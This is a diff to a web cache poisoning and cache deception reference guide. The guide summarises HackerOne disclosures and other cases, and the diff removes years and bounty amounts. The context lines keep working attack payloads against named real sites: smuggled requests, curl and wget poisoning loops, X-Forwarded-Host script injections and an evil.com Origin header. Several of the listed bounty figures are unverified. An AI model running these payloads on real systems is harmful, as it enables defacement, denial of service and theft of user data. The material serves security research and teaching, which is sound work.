@@ -380,84 +380,70 @@ The following real, verified HackerOne disclosures extend this skill across the 
     - Subclass: CL.TE request-smuggling desync to poison the edge cache with an off-site redirect
     - Payload: `POST /<account>/account` with `Content-Length: 144` + `Transfer-Encoding: chunked` and a second smuggled `GET /x` carrying `X-Forwarded-Host: <attacker>` — front/back servers desync; the off-site redirect response is cached and served to the next visitor
     - Root cause: inconsistent CL/TE handling between front-end proxy and backend + cache key ignoring `X-Forwarded-Host` → persistent off-site redirect (JS-import hijack → key-logger)
-    - Year: 2020
 
 2. **Shopify — Web Cache Deception leaks authenticated personal data via `.css` path append** (H1 #1271944)
     - Subclass: Web Cache Deception via a trusted static-extension cache rule + server path confusion
     - Payload: `GET https://help.shopify.com/{locale}/manual/{path}/<RANDOM>.css` — the CDN caches the authenticated page (username, email, CSRF token) because the URL ends in `.css`; a cookie-less request then returns the victim's data from the 404 body
     - Root cause: cacheability decided by URL file extension, not response Content-Type or auth state; victim must be in the same CDN region as the attacker
-    - Year: 2021 — low severity on shopify.com (leak requires shared regional cache)
 
 3. **U.S. Department of Defense — Cache poisoning DoS via oversized unkeyed header** (H1 #1183263)
     - Subclass: unkeyed header → cached 400 DoS (oversized header forces an error response the cache persists)
     - Payload: `GET /yeettest?yeettest=1` with a ~2,000-byte `yeetheadertest1` header — origin returns 400 and the cache stores it; a subsequent *clean* request to the same URL is served the cached 400 instead of the real 404
     - Root cause: cache stores error-level (400) responses under a key that ignores the oversized header; leaves the site unavailable for a full TTL
-    - Year: 2023
 
 4. **Acronis — X-Forwarded-Port / X-Forwarded-URL poisoning → DoS + stored-XSS spread** (H1 #1010858)
     - Subclass: unkeyed `X-Forwarded-Port`/`X-Forwarded-URL` reflected into cached HTML
     - Payload: `GET /zh-cn/careers/?<cache-buster>` with `x-forwarded-port: <value>` (and a poisoned `Origin: //evil.com`) — the port is echoed into the cached page; a cache-buster parameter hides the poison from clean traffic while a fresh visitor to the poisoned URL is served it
     - Root cause: cache key ignores `X-Forwarded-Port`/`X-Forwarded-URL`/`Origin` while the backend reflects them into HTML
-    - Year: 2020 — DoS; stored-XSS if the page reflects params unescaped
 
 5. **Shopify themes — Host header with arbitrary port → DoS** (H1 #1096609)
     - Subclass: unkeyed `Host` port reflection → poisoned canonical/asset links
     - Payload: `curl -k "https://themes.shopify.com:443/?<cache-buster>" -H "Host: themes.shopify.com:1337"` — a clean fetch of `/` still carries `themes.shopify.com:1337` in `rel=canonical` and asset URLs → the site is broken (resources on :1337 not served)
     - Root cause: cache key uses only the Host hostname, ignoring the port, while the backend echoes the full `Host:` line
-    - Year: 2021 — DoS (canonical/link corruption breaks the whole page)
 
 6. **GSA acquisition-uat — invalid-port `Host` poisoning → DoS** (H1 #1346618)
     - Subclass: unkeyed `Host` port → poisoned asset URL
     - Payload: `curl "https://acquisition-uat.gsa.gov/?cache-buster" -H "Host: acquisition-uat.gsa.gov:8888"` — the cache stores a page whose links point to `:8888`, making the app unreachable for users
     - Root cause: cache key ignores the Host port while the backend reflects it in the HTML; a cache-buster param is used to avoid poisoning clean traffic during the test
-    - Year: 2021
 
 7. **Smule — X-Forwarded-Host poisoning → CSRF + sensitive-data leakage** (H1 #504514)
     - Subclass: unkeyed `X-Forwarded-Host` reflected in action/footer links
     - Payload: `GET /s/smule_groups/user_groups/<user>` + `X-Forwarded-Host: localhost` — login POST targets, asset URLs, and the reuse origin are rewritten to the attacker host
     - Root cause: server trusts `X-Forwarded-Host` for link/API-origin generation while serving a revalidation cache, with no `Vary: X-Forwarded-Host`
-    - Year: 2019
 
 8. **Lyst — Web Cache Deception leaks logged-in session data via `.css`** (H1 #631589)
     - Subclass: Web Cache Deception (`.css` suffix on an authenticated route)
     - Payload: `https://www.lyst.com/shop/trends/mens-dress-shoes/blahblah.css` — a logged-in visit is cached WITH user context; a logged-out/incognito request returns the authenticated page with email and member_id
     - Root cause: the origin serves the dynamic model page for a `.css` URL, and the cache rule matches the extension, not the origin auth state
-    - Year: 2019 — PII leak
 
 9. **Chaturbate — Web Cache Deception exposes token/personal content via `.min.js`** (H1 #397508)
     - Attack URL: `https://chaturbate.com/my_collection/min.js` — a logged-in visit caches the private page; an unauthenticated visitor fetches the same URL and reads the victim's personal content + tokens
     - Subclass: reverse-proxy caches the dynamic object under the statically-keyed sub-path; the backend ignores the `.js` suffix and serves the account page
-    - Year: 2018 — tokens/PII leak to any unauthenticated user
 
 10. **Nextcloud (help.Nextcloud.com) — Web cache poisoning → stored XSS** (H1 #429747)
     - Subclass: unkeyed `X-Forwarded-Host` reflected → cached stored XSS
     - Attack: `while true; do wget "https://help.nextcloud.com/?<cache-buster>" --header 'X-Forwarded-Host: <attacker>/#' -qO- >/dev/null; done` repeated to poison the cache, then `wget ... -qO- | grep "<attacker>"` confirms the poisoned host is served to a clean visitor; the page becomes a stored XSS/deface/phishing vector
     - Root cause: `X-Forwarded-Host` drives URL generation but is not in the cache key and is unvalidated
-    - Year: 2018 — Stored XSS / deface / phishing
 
 11. **Discourse — X-Forwarded-Host reflected via FontAwesome `woff2` preload → stored XSS** (H1 #394016)
     - Subclass: unkeyed `X-Forwarded-Host` → XSS via asset/font `<link rel=preload href>` stored-cached for 1 min
     - Attack: `GET /?xx` + `Host: meta.discourse.org` + `X-Forwarded-Host: cacheattack'"><script>alert(document.domain)</script>` → reflected unescaped into `<link rel="preload" href="...fontawesome-webfont.woff2?...">` and the `@font-face src: url('...')`; the 1-minute cache persists it for all requests with the same request-line/Accept/Accept-Encoding
     - Root cause: Discourse `_special_font_face.html.erb` concatenates `X-Forwarded-Host` into the woff2 asset URL without escaping, and the page is cached on matching headers
-    - Year: 2018 — affected discourse.mozilla.org, forum.learning.mozilla.org, forum.glasswire.com, help.nextcloud.com, meta.discourse.org (High, $256)
 
 12. **catalog.data.gov — X-Forwarded-Host → DOM XSS via attacker JSON + CloudFront poisoning** (H1 #303730)
     - Subclass: DOM XSS through unkeyed `X-Forwarded-Host` reflected into `<body data-site-root>` + CloudFront cache persistence → stored XSS
     - Attack: `curl -H "x-forwarded-host: portswigger-labs.net/catalog.data.gov_json_xss/json.php?" "https://catalog.data.gov/dataset/consumer-complaint-database?dontpoisoneveryone=6"` — the poisoned `data-site-root` is cached by CloudFront; a victim visit reports a script that fetches the attacker JSON (`json.php`) and joins the `show_more` translation into an HTML template → `<svg onload=alert(document.domain)>` (deface of most pages)
     - Root cause: server trusts `X-Forwarded-Host` to set `data-site-root`/`data-locale-root`; a DOM sink writes the fetched JSON-derived property without escaping; CloudFront caches the poisoned 200, turning reflective source into stored XSS
-    - Year: 2018 — albinowax/GSA Bounty, High CVSS 8.6, $750 (cache-buster `dontpoisoneveryone=6` used to avoid mass-poisoning visitors)
 
 13. **Discourse-behind-CloudFlare — CSRF token + username cached → Account Takeover chain** (H1 #260697)
     - Subclass: WCD of CSRF tokens (Cloudflare mime-list caching) → ATO
     - Attack: `GET /u/<rand>.css` twice while signed in → `CF-Cache-Status: HIT` with `X-Discourse-Username` + `<meta name=csrf-token>`; fetch the same URL server-side from a Cloudflare region → steal token+username → POST email change → ATO
     - Root cause: cacheable pages (200 and 404) without `Cache-Control`/`Pragma`/`Expire` expose per-user CSRF token + username to a region-scoped cache; no `Vary` on auth
-    - Year: 2017 — Low/info on try.discourse.org, exploitable when a Cloudflare region cache fronts it
 
 14. **berush — Web Cache Deception leaks authenticated earnings + tokens via `.css` path append** (H1 #439021)
     - Subclass: Web Cache Deception (`.css` suffix on an authenticated, post-login confirmation route)
     - Payload: login, then `https://www.berush.com/en/register/confirmation/success/{none}.css` — the reverse proxy stores the authenticated page (earnings state, token info) under the `.css`-keyed cache even though the served Content-Type is `text/html`; a logged-out/incognito request to the same URL returns the victim's data
     - Root cause: caching decision uses the URL's static-looking extension, not the response `Content-Type` or the request's auth state; same vector as the reporter's earlier Chaturbate case (#397508)
-    - Year: 2018 — session/csrf-token exposure risk if the body carries session identifiers or security answers
 
 ---
 
@@ -536,11 +522,11 @@ with concurrent.futures.ThreadPoolExecutor(max_workers=50) as executor:
 4. **Selective Poison** — Target specific segments: mobile only, specific geography
 5. **API Chain Poison** — Poison `/api/config` to return attacker-controlled next endpoint
 
-## 20 Expert Tips from 25+ Case Studies ($200K+ Combined Bounties)
+## 20 Expert Tips from 25+ Case Studies
 
 1. Test error paths: 403/404/500 often cached but less scrutinized
 2. Framework headers beat generic: `X-Middleware-*` > `X-Forwarded-*`
-3. OAuth/auth endpoints = max bounty: PayPal $30,750
+3. OAuth/auth endpoints are highest-impact targets
 4. Multi-tenant SaaS: poison from account A, verify on B
 5. Supply chain thinking: one Algolia bug affects thousands of sites
 6. Mobile APIs underexplored: look for `X-App-Version`, `X-Device-ID`
@@ -561,9 +547,9 @@ with concurrent.futures.ThreadPoolExecutor(max_workers=50) as executor:
 
 ## New Case Studies (15+ Added)
 
-**GitHub — $4,850 Repo DoS** — `Content-Type: invalid-value-here` cached on unauthenticated repo pages. PURGE method amplified attack.
+**GitHub — Repo DoS** — `Content-Type: invalid-value-here` cached on unauthenticated repo pages. PURGE method amplified attack.
 
-**Private — $3,000 Critical XSS** — X-Forwarded-Host on 301 redirects for JS files. Affected main site + 21 subdomains.
+**Private — Critical XSS** — X-Forwarded-Host on 301 redirects for JS files. Affected main site + 21 subdomains.
 
 **Red Hat — Open Graph XSS** (Kettle) — `X-Forwarded-Host: a."><script>alert(1)</script>` cached in OG meta tags. Social media amplification.
 
@@ -575,40 +561,40 @@ with concurrent.futures.ThreadPoolExecutor(max_workers=50) as executor:
 
 **Apache Traffic Server — Fragment Attacks** — ATS forwarded `#/../?r=javascript:alert(1)` — affected Yahoo, Apple, Fortune 500.
 
-**Exodus Wallet — $2,500 Azure Blob DoS** — Invalid `Authorization` → cached 403 on wallet installer downloads.
+**Exodus Wallet — Azure Blob DoS** — Invalid `Authorization` → cached 403 on wallet installer downloads.
 
-**Algolia — $4,000 Supply Chain** — `X-Forwarded-Host` on search infra — Stripe, Twitch, Medium, Zendesk downstream.
+**Algolia — Supply Chain** — `X-Forwarded-Host` on search infra — Stripe, Twitch, Medium, Zendesk downstream.
 
 **Fastly — Surrogate-Key Poison** — `Surrogate-Control: max-age=86400` to extend poison TTL + selective purge.
 
-**Zendesk — $10,000 Multi-Tenant** — Shared cache pool: Company A poisons JS, Company B loads it.
+**Zendesk — Multi-Tenant** — Shared cache pool: Company A poisons JS, Company B loads it.
 
-**Steam — $7,500 Community Hub XSS** — `X-Forwarded-For` localization reflected and cached. 70M+ users.
+**Steam — Community Hub XSS** — `X-Forwarded-For` localization reflected and cached. 70M+ users.
 
-**Uber — $6,500 API Gateway** — `X-Uber-Client-ID` not in cache key → mobile apps load attacker config.
+**Uber — API Gateway** — `X-Uber-Client-ID` not in cache key → mobile apps load attacker config.
 
-**Netflix — $15,000 PII Leak** — Recommendation API cached per content ID, not per user → emails, history, payment data leaked.
+**Netflix — PII Leak** — Recommendation API cached per content ID, not per user → emails, history, payment data leaked.
 
-**PayPal — $30,750 Business ATO** — `X-Forwarded-Prefix` path traversal → OAuth token cache poison → full account access.
+**PayPal — Business ATO** — `X-Forwarded-Prefix` path traversal → OAuth token cache poison → full account access.
 
-## Value Bounty Reference
+## Case Reference
 
-| Program | Bounty | Class |
-|---------|--------|-------|
-| PayPal | $30,750 | OAuth token poison via X-Forwarded-Prefix |
-| Netflix | $15,000 | Multi-tenant PII cache leak |
-| Zendesk | $10,000 | Cross-tenant cache contamination |
-| Steam | $7,500 | XSS via X-Forwarded-For |
-| Uber | $6,500 | API gateway config poison |
-| Shopify | $6,300 | Multi-host X-Forwarded-Host |
-| GitHub | $4,850 | Content-Type DoS |
-| Algolia | $4,000 | Supply chain search poison |
-| Private | $3,000 | XSS via JS redirect cache |
-| PayPal (WCD) | $3,000 | Classic Web Cache Deception |
-| Exodus | $2,500 | Azure Blob auth 403 DoS |
-| HackerOne | $2,500 | X-Forwarded-Port DoS |
-| GitLab | $2,500 | Method-override GCS bleed |
-| Next.js | Six-fig | RSC + SSG confusion |
+| Program | Class |
+|---------|-------|
+| PayPal | OAuth token poison via X-Forwarded-Prefix |
+| Netflix | Multi-tenant PII cache leak |
+| Zendesk | Cross-tenant cache contamination |
+| Steam | XSS via X-Forwarded-For |
+| Uber | API gateway config poison |
+| Shopify | Multi-host X-Forwarded-Host |
+| GitHub | Content-Type DoS |
+| Algolia | Supply chain search poison |
+| Private | XSS via JS redirect cache |
+| PayPal (WCD) | Classic Web Cache Deception |
+| Exodus | Azure Blob auth 403 DoS |
+| HackerOne | X-Forwarded-Port DoS |
+| GitLab | Method-override GCS bleed |
+| Next.js | RSC + SSG confusion |
 
 ## Tools & Automation
 
